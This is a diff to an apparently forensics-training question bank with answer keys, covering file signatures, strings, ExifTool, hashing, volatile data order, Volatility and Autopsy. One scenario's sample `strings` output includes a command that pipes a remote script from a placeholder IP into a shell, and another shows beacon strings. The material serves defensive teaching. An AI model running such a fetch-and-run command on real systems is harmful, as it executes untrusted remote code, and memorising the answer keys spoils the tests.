@@ -39,14 +39,18 @@ concepts:
       - id: for-signature-values-def
         kind: definition
         format: mcq
-        prompt: In the file signature list, which hex bytes at offset 0 identify a **PNG** image?
+        prompt: "An analyst dumps the start of an unnamed carved file and sees the line below. Using the file signature list, what kind of file is it?"
+        code:
+          lang: text
+          text: |-
+            00000000: 8950 4e47 0d0a 1a0a 0000 000d 4948 4452  .PNG........IHDR
         choices:
-          - 89 50 4E 47 0D 0A 1A 0A
-          - 25 50 44 46 2D
-          - 7F 45 4C 46
-          - 50 4B 03 04
+          - A PNG image
+          - A PDF document
+          - An ELF executable
+          - A zip archive
         answer: 0
-        explanation: "`89 50 4E 47 0D 0A 1A 0A` is the PNG signature. `25 50 44 46 2D` is PDF, `7F 45 4C 46` is ELF and `50 4B 03 04` is zip."
+        explanation: "`89 50 4E 47 0D 0A 1A 0A` is the PNG signature and the dump's text column shows `PNG`. `25 50 44 46 2D` is PDF, `7F 45 4C 46` is ELF and `50 4B 03 04` is zip."
       - id: for-signature-values-sit
         kind: situational
         format: mcq
@@ -62,20 +66,19 @@ concepts:
         kind: application
         format: dropdown
         templateStyle: code
-        prompt: Complete the signature table so each hex signature is matched to its file type.
+        prompt: Three files were carved from unallocated space and their first line was dumped. Identify the type of each from its signature.
         template: |-
-          Hex signature              Type
-          {{0}}              PDF document
-          {{1}}   PNG image
-          {{2}}                    ELF executable
+          00000000: 7f45 4c46 0201 0100  .ELF....   {{0}}
+          00000000: 2550 4446 2d31 2e37  %PDF-1.7   {{1}}
+          00000000: 504b 0304 1400 0600  PK......   {{2}}
         blanks:
-          - options: ["25 50 44 46 2D", "89 50 4E 47 0D 0A 1A 0A", "7F 45 4C 46", "4D 5A"]
+          - options: ["ELF executable", "PDF document", "zip-based archive", "Windows executable"]
             answer: 0
-          - options: ["25 50 44 46 2D", "89 50 4E 47 0D 0A 1A 0A", "7F 45 4C 46", "50 4B 03 04"]
+          - options: ["ELF executable", "PDF document", "zip-based archive", "Windows executable"]
             answer: 1
-          - options: ["25 50 44 46 2D", "89 50 4E 47 0D 0A 1A 0A", "7F 45 4C 46", "4D 5A"]
+          - options: ["ELF executable", "PDF document", "zip-based archive", "Windows executable"]
             answer: 2
-        explanation: "PDF is `25 50 44 46 2D` (`%PDF-`), PNG is `89 50 4E 47 0D 0A 1A 0A` and ELF is `7F 45 4C 46`. `4D 5A` (`MZ`) is the exe/dll signature."
+        explanation: "`7F 45 4C 46` is ELF, `25 50 44 46 2D` (`%PDF-`) is PDF and `50 4B 03 04` (`PK`) is zip or a zip-based format. The Windows executable family starts with `4D 5A` (`MZ`)."
 
   - id: for-ext-vs-header
     title: File headers versus file extensions
@@ -183,18 +186,18 @@ concepts:
       - id: for-file-opts-app
         kind: application
         format: match
-        prompt: Match each `file` option to what it does.
+        prompt: Match each triage task to the `file` option that does it.
         tiles: ["-b", "-i", "-z", "-s", "-v"]
         targets:
-          - label: Do not prepend filenames to output lines
+          - label: Feed only the type, without the filename, into a script
             answer: 0
-          - label: Output mime type strings
+          - label: Get a MIME type such as `text/plain; charset=us-ascii` for a log parser
             answer: 1
-          - label: Try to look inside compressed files
+          - label: Classify what is inside a compressed evidence file
             answer: 2
-          - label: Also read block or character special files
+          - label: Identify the filesystem inside a raw disk partition such as `/dev/sdb1`
             answer: 3
-        explanation: "`-b` is brief mode, `-i` is mime output, `-z` uncompresses and `-s` reads special files. `-v` only prints the version."
+        explanation: "`-b` is brief mode, `-i` is mime output, `-z` tries to look inside compressed files and `-s` reads block or character special files. `-v` only prints the version."
 
   - id: for-strings-cmd
     title: The strings command
@@ -300,7 +303,7 @@ concepts:
       - id: for-autopsy-case-ident
         kind: identification
         format: typed
-        prompt: "The main Autopsy case configuration file has this extension (include the dot)."
+        prompt: "You hand a colleague an Autopsy case folder to reopen. The main case configuration file she must browse to has which extension (include the dot)?"
         answers: [".aut", "aut"]
         explanation: The main Autopsy case configuration file has an `.aut` extension, and it is what Open Case browses to in single-user mode.
 
@@ -454,8 +457,8 @@ concepts:
       - id: for-autopsy-filetype-ident
         kind: identification
         format: typed
-        prompt: "In Autopsy, File Type ID results appear in the views area of the tree under Views, File Types, By ____ ____ (two words)."
-        answers: [MIME Type, MIME type, mime type]
+        prompt: "You want Autopsy to list files grouped by the content type it detected from signatures, not by name. Under Views, File Types, which grouping do you open? Answer as \"By ____ ____\" (two words after By)."
+        answers: [MIME Type, MIME type, mime type, By MIME Type]
         explanation: Results are under Views, File Types, By MIME Type.
         source: autopsy-docs#File Types / Seeing Results
 
@@ -678,9 +681,9 @@ concepts:
       - id: for-mem-symbol-ident
         kind: identification
         format: typed
-        prompt: "Volatility 3 uses the de facto naming convention module!____ to refer to symbols."
-        answers: [symbol, "`symbol`"]
-        explanation: The convention is module!symbol.
+        prompt: "A plugin needs the symbol `init_task` from the module named `kernel`. How is it written in Volatility 3's de facto naming convention for symbols?"
+        answers: ["kernel!init_task", "`kernel!init_task`"]
+        explanation: The convention is module!symbol, so the kernel's init_task symbol is written kernel!init_task.
 
   - id: for-mem-plugin
     title: Volatility plugins and TreeGrid
@@ -1046,3 +1049,430 @@ concepts:
           - options: [message digest, MAC times, file signature]
             answer: 0
         explanation: Integrity verification typically computes the message digest of original and copied data and compares them. A file signature identifies file type, not integrity.
+
+  - id: for-inv-magic-mismatch
+    title: "Investigation: magic bytes that contradict the extension"
+    source: wiki-file-signatures#Overview
+    variants:
+      - id: for-inv-magic-mismatch-sit
+        kind: situational
+        format: mcq
+        prompt: An email gateway at Halden Freight quarantined `invoice_q3.pdf`. The analyst dumps the start of the file. What is this file, and what should she do with the name?
+        code:
+          lang: text
+          text: |-
+            $ xxd -l 32 invoice_q3.pdf
+            00000000: 4d5a 9000 0300 0000 0400 0000 ffff 0000  MZ..............
+            00000010: b800 0000 0000 0000 4000 0000 0000 0000  ........@.......
+        choices:
+          - A Windows executable (`MZ` signature) wearing a `.pdf` name, so the extension should not be trusted
+          - A genuine PDF document, because the file name ends in `.pdf`
+          - A zip archive or a format based on zip, such as a Word document
+          - A Linux ELF binary, because the dump contains readable letters
+        answer: 0
+        explanation: "`4D 5A` (`MZ`) is the signature of the Windows executable family (exe, dll), while a PDF starts with `25 50 44 46 2D` (`%PDF-`). The extension is the part a user can change freely."
+        source: nist-sp800-86#47
+      - id: for-inv-magic-mismatch-app
+        kind: application
+        format: multi
+        prompt: "The first bytes of four files recovered from a shared drive are shown. Which two files have a name that contradicts their signature? (Choose two.)"
+        code:
+          lang: text
+          text: |-
+            report.pdf   50 4B 03 04 14 00 06 00
+            logo.png     89 50 4E 47 0D 0A 1A 0A
+            notes.txt    7F 45 4C 46 02 01 01 00
+            photo.jpg    FF D8 FF E0 00 10 4A 46
+        choices:
+          - report.pdf
+          - logo.png
+          - notes.txt
+          - photo.jpg
+        answers: [0, 2]
+        explanation: "`50 4B 03 04` is a zip signature, not PDF (`25 50 44 46 2D`), and `7F 45 4C 46` is an ELF executable, not text. The PNG and JPEG (`FF D8 FF`) signatures match their names."
+      - id: for-inv-magic-mismatch-app-2
+        kind: application
+        format: mcq
+        prompt: "A colleague flags `budget_2027.xlsx` as a disguised archive because its first bytes are shown below. Is she right?"
+        code:
+          lang: text
+          text: |-
+            $ xxd -l 16 budget_2027.xlsx
+            00000000: 504b 0304 1400 0600 0800 0000 2100 b5c9  PK..........!...
+        choices:
+          - No. The `PK` zip signature is also used by formats based on zip, and the xlsx format is one of them, so this is not a mismatch by itself.
+          - Yes. `50 4B 03 04` identifies a zip archive only, so any other extension proves the name was changed.
+          - Yes. A spreadsheet must start with readable text, and `PK` is not text.
+          - No. `50 4B 03 04` is the signature of an empty or spanned archive, which is harmless.
+        answer: 0
+        explanation: "The zip signature entry covers formats based on zip, including OOXML files such as xlsx. The empty and spanned archives use `50 4B 05 06` and `50 4B 07 08`. A mismatch needs a signature that no format with that extension uses."
+
+  - id: for-inv-file-output
+    title: "Investigation: reading file command output"
+    source: man-file#DESCRIPTION top
+    variants:
+      - id: for-inv-file-output-sit
+        kind: situational
+        format: mcq
+        prompt: "An analyst runs `file` over a folder of attachments pulled from a mail server. Which attachment is most likely an executable that someone gave a document name?"
+        code:
+          lang: text
+          text: |-
+            $ file /evidence/inbox/*
+            /evidence/inbox/invoice_0412.pdf: ELF 32-bit LSB executable, Intel 80386, stripped
+            /evidence/inbox/readme.txt:       ASCII text
+            /evidence/inbox/blob.bin:         data
+            /evidence/inbox/empty.log:        empty
+        choices:
+          - invoice_0412.pdf
+          - readme.txt
+          - blob.bin
+          - empty.log
+        answer: 0
+        explanation: "The printed type usually contains one of the words text, executable or data. The word executable on a `.pdf` name is the contradiction; `file` ignores the name and uses its tests."
+      - id: for-inv-file-output-app
+        kind: application
+        format: match
+        prompt: Match each piece of `file` output to what it tells the analyst.
+        tiles: ["ELF 32-bit LSB executable", "data", "ASCII text", "empty", "block special (0/0)"]
+        targets:
+          - label: A magic test matched an executable format
+            answer: 0
+          - label: No test identified it; anything else, usually binary or non-printable
+            answer: 1
+          - label: Readable text
+            answer: 2
+          - label: A filesystem test showed it has no content
+            answer: 3
+        explanation: "`file` runs filesystem tests, magic tests and language tests, and the first success is printed. `block special` is a special file such as a raw disk device, not any of these."
+      - id: for-inv-file-output-app-2
+        kind: application
+        format: mcq
+        prompt: "`file` reports `blob.bin: data` for an unknown item from a compromised web server. What is the correct reading?"
+        choices:
+          - It was not identified; `data` means anything else, usually binary or non-printable, so it needs further examination
+          - It is harmless, because only an `executable` result can be dangerous
+          - It is plain text, because no binary format matched
+          - It is an empty file, which a filesystem test would have reported
+        answer: 0
+        explanation: "A file that cannot be identified is simply said to be data. It is not a verdict that the file is benign; `executable` and `text` are the other usual words."
+
+  - id: for-inv-strings-ioc
+    title: "Investigation: readable strings inside a binary"
+    source: man-strings#DESCRIPTION top
+    variants:
+      - id: for-inv-strings-ioc-sit
+        kind: situational
+        format: mcq
+        prompt: An analyst at Brightwave Media runs `strings` on a binary found in `/tmp` on a web server. Which conclusion is best supported by the output?
+        code:
+          lang: text
+          text: |-
+            $ strings -n 6 update.bin
+            /lib64/ld-linux-x86-64.so.2
+            libcurl.so.4
+            curl -s http://203.0.113.45:8080/s.sh | sh
+            /tmp/.cache/update
+            GCC: (Debian 12.2.0-14) 12.2.0
+        choices:
+          - It contains an embedded command that fetches a script from a remote host and pipes it to a shell, so the IP and URL should be recorded and checked
+          - It is a benign build artifact, because the library and GCC lines are ordinary
+          - It is a plain text file, because every line is readable
+          - The command was executed and the remote script ran, because `strings` records what a program did
+        answer: 0
+        explanation: "`strings` only prints the printable sequences stored in the file, which is mainly useful for non-text files; it does not run anything. A URL, an IP and a shell command inside a binary are leads, not proof of execution."
+      - id: for-inv-strings-ioc-app
+        kind: application
+        format: dropdown
+        templateStyle: code
+        prompt: "`strings sample.exe | grep -i http` finds nothing, but a sandbox saw the sample contact a web server. Complete the command to also search 16-bit little-endian strings and print each hexadecimal offset."
+        template: |-
+          strings {{0}} {{1}} sample.exe | grep -i http
+        blanks:
+          - options: ["-e l", "-e s", "-n 16", "-f"]
+            answer: 0
+          - options: ["-t x", "-t o", "-a", "-d"]
+            answer: 0
+        explanation: "`-e l` selects 16-bit littleendian characters, useful for wide character strings such as UTF-16, and `-t x` prints the offset in hexadecimal. The default `-e s` only finds single 7-bit-byte characters."
+        source: man-strings#OPTIONS top
+      - id: for-inv-strings-ioc-app-2
+        kind: application
+        format: typed
+        prompt: "From this `strings` output on a suspicious beacon, which IP address does the program contact? Give the address only."
+        code:
+          lang: text
+          text: |-
+            $ strings -n 8 -t x beacon.bin
+              2a40 GET /gate.php HTTP/1.1
+              2a5e Host: 198.51.100.23
+              2a74 User-Agent: Mozilla/5.0
+              2b10 /bin/sh -c
+        answers: ["198.51.100.23"]
+        explanation: "The `Host:` line holds the address, and `-t x` put the hexadecimal offset in front of each string so each one can be located in the file."
+        source: man-strings#OPTIONS top
+
+  - id: for-inv-exif-photo
+    title: "Investigation: ExifTool metadata of a recovered photo"
+    source: exiftool-docs#Input-output text formatting
+    variants:
+      - id: for-inv-exif-photo-sit
+        kind: situational
+        format: mcq
+        prompt: "A recovered photo might show where an insider was standing. Which part of this ExifTool output is the lead for the location?"
+        code:
+          lang: text
+          text: |-
+            $ exiftool -G1 -s recovered_0042.jpg
+            [System]  FileName         : recovered_0042.jpg
+            [File]    FileType         : JPEG
+            [IFD0]    Make             : Canon
+            [IFD0]    Model            : Canon EOS 80D
+            [ExifIFD] CreateDate       : 2026:03:14 21:42:10
+            [GPS]     GPSLatitude      : 51 deg 30' 26.00" N
+            [GPS]     GPSLongitude     : 0 deg 7' 39.00" W
+        choices:
+          - The GPS group tags, such as GPSLatitude and GPSLongitude
+          - The FileType line, which says JPEG
+          - The Make and Model lines, which name the camera
+          - The FileName line, which names the recovered file
+        answer: 0
+        explanation: "The GPS tags hold the coordinates. Camera make and model identify the device, not the place, and `-G1` simply prints the group name beside each tag."
+        source: exiftool-docs#Special features
+      - id: for-inv-exif-photo-app
+        kind: application
+        format: dropdown
+        templateStyle: code
+        prompt: "Complete the command that prints every tag in the GPS group of the evidence copy, with the group name on each line, without changing the file."
+        template: |-
+          exiftool {{0}} -{{1}}:All recovered_0042.jpg
+        blanks:
+          - options: ["-G", "-tagsFromFile", "-geotag"]
+            answer: 0
+          - options: ["GPS", "File", "Doc1"]
+            answer: 0
+        explanation: "`-G` prints the group name for each tag, and `-GPS:All` extracts every tag of the GPS group. `-tagsFromFile` and `-geotag` are for copying or writing tags, which would alter the file."
+        source: exiftool-docs#Tag operations
+      - id: for-inv-exif-photo-app-2
+        kind: application
+        format: mcq
+        prompt: "ExifTool on a second recovered image prints only file-level tags and no Make, Model or GPS. What is the safest conclusion?"
+        code:
+          lang: text
+          text: |-
+            $ exiftool -G1 recovered_0043.bmp
+            [System]  FileName         : recovered_0043.bmp
+            [File]    FileType         : BMP
+            [File]    ImageWidth       : 1600
+            [File]    ImageHeight      : 1200
+        choices:
+          - A bitmap-format graphic cannot include this kind of metadata, so the missing camera and GPS data is expected and proves nothing about tampering
+          - The camera metadata was deliberately stripped before the file was copied
+          - GPS must have been turned off on the camera that took the picture
+          - ExifTool failed, so the file should be re-acquired
+        answer: 0
+        explanation: "Only certain graphics files include metadata: JPEG-format graphics might, bitmap-format graphics cannot. The tempting wrong answer is that someone stripped it."
+        source: nist-sp800-86#46
+
+  - id: for-inv-hash-verify
+    title: "Investigation: verifying a forensic image with digests"
+    source: nist-sp800-86#40
+    variants:
+      - id: for-inv-hash-verify-sit
+        kind: situational
+        format: mcq
+        prompt: "After imaging a laptop drive at Cobalt Ridge Bank, an analyst compares the digests. What do these results mean?"
+        code:
+          lang: text
+          text: |-
+            $ sha1sum /dev/sdb
+            86f7e437faa5a7fce15d1ddcb9eaeaea377667b8  /dev/sdb
+            $ sha1sum evidence.dd
+            e9d71f5ee7c92d6dc9e92ffdad17b8bd49418f98  evidence.dd
+        choices:
+          - The copy is not an exact duplicate of the original, so it cannot be relied on and the acquisition should be investigated and repeated
+          - The image is fine, because a digest of a copy is expected to differ from the original
+          - The image is fine, because only the file timestamps differ and a digest ignores content
+          - The two differ only slightly, so the image is mostly intact and can be used for examination
+        answer: 0
+        explanation: "A message digest is a hash with the property that changing a single bit causes a completely different digest, so any mismatch means the copy is not an exact duplicate. A near-match does not exist."
+      - id: for-inv-hash-verify-app
+        kind: application
+        format: order
+        prompt: "Put the integrity steps for a bit stream image in the order the guide describes."
+        items:
+          - Compute and record the digest of the original media before imaging
+          - Create the bit stream image
+          - Compute the digest of the copy and compare it with the original digest
+          - Compute the digest of the original media again to check the imaging did not alter it
+          - Document all results
+        explanation: "The original's digest is recorded before the image is made, the copy's digest is compared afterwards, and the original is hashed again to show the process did not alter it."
+      - id: for-inv-hash-verify-app-2
+        kind: application
+        format: mcq
+        prompt: "The copy matches the original, but the second hash of the original does not. What does this indicate?"
+        code:
+          lang: text
+          text: |-
+            before imaging   sha1(original)  86f7e437faa5a7fce15d1ddcb9eaeaea377667b8
+            image            sha1(image)     86f7e437faa5a7fce15d1ddcb9eaeaea377667b8
+            after imaging    sha1(original)  3c363836cf4e16666669a25da280a1865c2d2874
+        choices:
+          - The imaging process altered the original media, which must be documented even though the image matches the first digest
+          - Everything is fine, because the copy matches the original's first digest
+          - The image is corrupt, because digests of copies must match every later digest
+          - The tool computed the digest wrongly the second time, so the third line can be ignored
+        answer: 0
+        explanation: "The original is hashed again after imaging specifically to verify that the process did not alter it. A matching image alone does not show the original was left untouched."
+
+  - id: for-inv-volatile-order
+    title: "Investigation: what to acquire first on a live system"
+    source: nist-sp800-86#56
+    variants:
+      - id: for-inv-volatile-order-sit
+        kind: situational
+        format: mcq
+        prompt: "A web server at Tidewater Bank is still running and showing an outbound session to an unknown host. The on-call admin proposes pulling the power cord to preserve the disk. By the guide, which action comes first?"
+        choices:
+          - Collect volatile data, starting with network connections, before any shutdown
+          - Pull the power cord now, since the disk is the only evidence that matters
+          - Reboot into a clean toolkit so the system is in a known state
+          - Image the disk first, because non-volatile data is always acquired before volatile data
+        answer: 0
+        explanation: "Volatile data is lost when the computer is powered down, and powering off or even disconnecting from the network can eliminate the opportunity to collect it. Acquiring volatile data should generally be given priority over non-volatile data."
+        source: nist-sp800-86#53
+      - id: for-inv-volatile-order-app
+        kind: application
+        format: order
+        prompt: "Put these volatile data types in the order the guide recommends collecting them, first to last."
+        items:
+          - Network connections
+          - Login sessions
+          - Contents of memory
+          - Running processes
+          - Open files
+          - Network configuration
+        explanation: "Network connections and login sessions come first because connections can time out and the list of connected users varies. Less changeable data such as network configuration comes later."
+      - id: for-inv-volatile-order-app-2
+        kind: application
+        format: mcq
+        prompt: "A busy server holds the attacker's process in RAM and an `access.log` that is overwritten every few minutes on disk. Which statement fits the guide's prioritization?"
+        choices:
+          - Volatility is one factor, and non-volatile data can be dynamic too, so the fast-overwritten log should also be acquired early
+          - All non-volatile data can safely wait until every volatile source is finished
+          - Only the amount of effort required matters, so acquire the easiest source first
+          - Only likely value matters, so volatility can be ignored
+        answer: 0
+        explanation: "The plan prioritizes sources by likely value, volatility and effort. Non-volatile data may be somewhat dynamic, for example log files overwritten as new events occur."
+        source: nist-sp800-86#27
+
+  - id: for-inv-vol-process
+    title: "Investigation: suspicious processes in Volatility output"
+    source: volatility-docs#Linux Tutorial / linux.pstree
+    variants:
+      - id: for-inv-vol-process-sit
+        kind: situational
+        format: mcq
+        prompt: "An analyst at Meridian Ledger runs `linux.pstree` on a memory image of a web server. What stands out?"
+        code:
+          lang: text
+          text: |-
+            $ python3 vol.py -f web01.lime linux.pstree
+            OFFSET (V)         PID   TID   PPID  COMM
+            0x8e2a1c3b0000     1     1     0     systemd
+            * 0x8e2a1c3b4a80   912   912   1     apache2
+            ** 0x8e2a1d0c2100  2210  2210  912   sh
+            *** 0x8e2a1d0c5e40 2215  2215  2210  bash
+            **** 0x8e2a1d0c9a00 2231 2231  2215  python3
+        choices:
+          - A web service spawning a long chain of shell execution, an unexpected parent-child relationship to investigate
+          - Normal startup, because every service is a child of systemd
+          - An orphaned child process whose parent has already exited
+          - Normal kernel activity, because the tree starts at PID 1
+        answer: 0
+        explanation: "`linux.pstree` helps identify unusual process structures such as orphaned children, injected children under legitimate parents and long chains of shell execution. Here every parent is alive, so this is not an orphan."
+      - id: for-inv-vol-process-app
+        kind: application
+        format: multi
+        prompt: "`linux.malfind` flagged this process. Which two parts of the output are the key indicators? (Choose two.)"
+        code:
+          lang: text
+          text: |-
+            PID   Process  Start             End               Path               Protection
+            1186  cron     0x7f3a5c120000    0x7f3a5c121000    Anonymous Mapping  rwx
+        choices:
+          - The path is an anonymous mapping, not backed by a file
+          - The protection is rwx (read-write-execute)
+          - The PID is above 1000
+          - The start address begins with 0x7f
+        answers: [0, 1]
+        explanation: "An anonymous mapping with rwx protection is memory often used for injected code; rwx is uncommon for legitimate regions. The PID and address range are not indicators."
+        source: volatility-docs#Linux Tutorial / linux.malfind
+      - id: for-inv-vol-process-app-2
+        kind: application
+        format: typed
+        prompt: "Reading this `linux.pslist` output by PID and PPID, which process is the service at the top of the chain that spawned `python3`? Give its COMM name."
+        code:
+          lang: text
+          text: |-
+            OFFSET (V)       PID   TID   PPID  COMM     UID GID EUID EGID
+            0x8e2a1c3b0000   1     1     0     systemd  0   0   0    0
+            0x8e2a1c3b4a80   912   912   1     apache2  33  33  33   33
+            0x8e2a1d0c2100   2210  2210  912   sh       33  33  33   33
+            0x8e2a1d0c5e40   2215  2215  2210  bash     33  33  33   33
+            0x8e2a1d0c9a00   2231  2231  2215  python3  33  33  33   33
+        answers: [apache2, "`apache2`"]
+        explanation: "`linux.pslist` lists processes with their PIDs and PPIDs: python3 (2231) has parent 2215 (bash), then 2210 (sh), then 912 (apache2), whose own parent is systemd."
+        source: volatility-docs#Linux Tutorial / linux.pslist
+
+  - id: for-inv-autopsy-task
+    title: "Investigation: picking the Autopsy feature for a task"
+    source: autopsy-docs#Timeline / Visualization Types
+    variants:
+      - id: for-inv-autopsy-task-sit
+        kind: situational
+        format: mcq
+        prompt: "An analyst at Harbor Mutual opens Autopsy's Timeline for a workstation image and sees this per-day activity. She wants to know what happened around the busy day. What is her next step?"
+        code:
+          lang: text
+          text: |-
+            Counts View (events per day)
+            2026-03-09     14
+            2026-03-10     11
+            2026-03-11      9
+            2026-03-12  4,806
+            2026-03-13     17
+        choices:
+          - Move to the Details View for the spike's time frame to see which specific events occurred
+          - Stay in the Counts View, which lists the individual events
+          - Add another data source to the case
+          - Re-run the hash lookup ingest module on the whole image
+        answer: 0
+        explanation: "The Counts View shows how much activity occurred but not specific events. The Details View is generally used after the Counts View identifies the period of interest."
+      - id: for-inv-autopsy-task-app
+        kind: application
+        format: match
+        prompt: "Match each investigation task to the Autopsy component that does it."
+        tiles: [Ingest modules, Timeline, File Type ID module, Data source, Case]
+        targets:
+          - label: Run hash lookup, keyword search and web artifact extraction over an image in the background
+            answer: 0
+          - label: Work out when major web activity occurred or when external devices were plugged in
+            answer: 1
+          - label: Identify files by internal signature so an extension mismatch can be found
+            answer: 2
+          - label: The disk image you analyze, which must stay accessible during the analysis
+            answer: 3
+        explanation: "Ingest modules analyze the data and parse file contents, while the Timeline answers when-questions. The Case is the container that holds data sources."
+        source: autopsy-docs#Timeline / Table of Contents
+      - id: for-inv-autopsy-task-app-2
+        kind: application
+        format: order
+        prompt: "Put the workflow for investigating a disk image in Autopsy in order."
+        items:
+          - Create a case
+          - Add the disk image as a data source
+          - Configure and run the ingest modules
+          - Open the Timeline in the Counts View
+          - Switch to the Details View for the period of interest
+        explanation: "A case must exist before a data source is added, the ingest configuration dialog appears right after adding it, and the Details View is used after the Counts View."
+        source: autopsy-docs#Ingest Modules / Table of Contents
